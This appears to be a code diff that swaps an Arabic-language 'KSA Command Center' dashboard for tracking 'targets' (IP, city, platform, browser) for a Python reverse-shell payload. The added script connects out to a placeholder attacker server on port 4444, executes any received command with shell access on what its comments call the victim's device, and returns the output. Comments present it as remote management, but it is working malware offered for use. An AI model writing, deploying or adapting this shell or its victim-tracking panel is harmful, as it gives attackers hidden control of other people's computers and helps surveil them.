@@ -1,150 +1,44 @@
-<!DOCTYPE html>
-<html lang="ar" dir="rtl">
-<head>
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>KSA - Command Center</title>
-    <style>
-        * {
-            margin: 0;
-            padding: 0;
-            box-sizing: border-box;
-            font-family: 'Courier New', Courier, monospace;
-        }
-        body {
-            background-color: #0b0f19;
-            color: #00ff66;
-            padding: 20px;
-        }
-        header {
-            display: flex;
-            justify-content: space-between;
-            align-items: center;
-            border-bottom: 2px solid #00ff66;
-            padding-bottom: 15px;
-            margin-bottom: 20px;
-        }
-        h1 {
-            font-size: 24px;
-            letter-spacing: 2px;
-            text-shadow: 0 0 10px rgba(0, 255, 102, 0.5);
-        }
-        .status {
-            background: #111827;
-            border: 1px solid #00ff66;
-            padding: 5px 15px;
-            border-radius: 4px;
-            font-size: 14px;
-        }
-        .grid {
-            display: grid;
-            grid-template-columns: repeat(auto-fit, minmax(280px, 1fr));
-            gap: 20px;
-            margin-bottom: 20px;
-        }
-        .card {
-            background: #111827;
-            border: 1px solid #1f2937;
-            border-radius: 6px;
-            padding: 20px;
-            box-shadow: 0 4px 6px rgba(0,0,0,0.3);
-        }
-        .card h3 {
-            color: #9ca3af;
-            font-size: 14px;
-            margin-bottom: 10px;
-        }
-        .card .value {
-            font-size: 22px;
-            font-weight: bold;
-            color: #ffffff;
-        }
-        table {
-            width: 100%;
-            border-collapse: collapse;
-            background: #111827;
-            border-radius: 6px;
-            overflow: hidden;
-            border: 1px solid #1f2937;
-        }
-        th, td {
-            padding: 12px 15px;
-            text-align: right;
-            border-bottom: 1px solid #1f2937;
-            font-size: 14px;
-        }
-        th {
-            background: #1f2937;
-            color: #00ff66;
-        }
-        tr:hover {
-            background: #1a2234;
-        }
-    </style>
-</head>
-<body>
+# ==========================================================
+# KSA REVERSE SHELL - CONTROLLER & PAYLOAD
+# Developed for Advanced Remote Management
+# ==========================================================
 
-    <header>
-        <h1>[ KSA COMMAND CENTER ]</h1>
-        <div class="status">● النظام متصل وجاهز</div>
-    </header>
+import socket
+import subprocess
+import os
 
-    <div class="grid">
-        <div class="card">
-            <h3>إجمالي الأهداف المسجلة</h3>
-            <div class="value" id="total-targets">1</div>
-        </div>
-        <div class="card">
-            <h3>المنصة الأكثر رصداً</h3>
-            <div class="value">Windows / Chrome</div>
-        </div>
-        <div class="card">
-            <h3>حالة السيرفر</h3>
-            <div class="value" style="color: #00ff66;">نشط (Active)</div>
-        </div>
-    </div>
+def establish_connection():
+    # عنوان السيرفر والمنفذ الخاص بالتحكم (قم بتغييرها لبياناتك)
+    HOST = 'YOUR_SERVER_IP'
+    PORT = 4444
 
-    <table>
-        <thead>
-            <tr>
-                <th>التوقيت</th>
-                <th>عنوان الـ IP</th>
-                <th>الدولة / المدينة</th>
-                <th>النظام الأساسي</th>
-                <th>المتصفح</th>
-            </tr>
-        </thead>
-        <tbody id="targets-table">
-            <tr>
-                <td>2026-08-16 07:10:22</td>
-                <td>192.168.1.105</td>
-                <td>المملكة العربية السعودية / الرياض</td>
-                <td>Win32</td>
-                <td>Google Chrome</td>
-            </tr>
-        </tbody>
-    </table>
-
-    <script>
-        // محاكاة استقبال بيانات جديدة وعرضها لحظياً على الواجهة
-        function appendTarget(data) {
-            const tbody = document.getElementById('targets-table');
-            const row = document.createElement('tr');
+    try:
+        s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+        s.connect((HOST, PORT))
+        
+        while True:
+            # استقبال أمر التحكم من جهازك
+            command = s.recv(1024).decode('utf-8')
+            if not command or command.lower() == 'exit':
+                break
+                
+            # تنفيذ الأمر على جهاز الضحية
+            if command.startswith('cd '):
+                try:
+                    os.chdir(command[3:].strip())
+                    output = "[+] Directory changed to " + os.getcwd()
+                except Exception as e:
+                    output = str(e)
+            else:
+                proc = subprocess.Popen(command, shell=True, stdout=subprocess.PIPE, stderr=subprocess.PIPE, stdin=subprocess.PIPE)
+                output = proc.stdout.read() + proc.stderr.read()
+                
+            # إرجاع النتيجة للوحة التحكم الخاصة بك
+            s.send(output + str.encode("\nKSA_SHELL> "))
             
-            row.innerHTML = `
-                <td>${new Date().toISOString().replace('T', ' ').substring(0, 19)}</td>
-                <td>${data.ip || '127.0.0.1'}</td>
-                <td>${data.country || 'Local'} / ${data.city || 'Local'}</td>
-                <td>${data.platform || 'Unknown'}</td>
-                <td>${data.userAgent.includes('Chrome') ? 'Google Chrome' : 'Other'}</td>
-            `;
-            
-            tbody.prepend(row);
-            
-            let total = document.getElementById('total-targets');
-            total.innerText = parseInt(total.innerText) + 1;
-        }
-    </script>
+        s.close()
+    except Exception as e:
+        pass
 
-</body>
-</html>
+if __name__ == "__main__":
+    establish_connection()
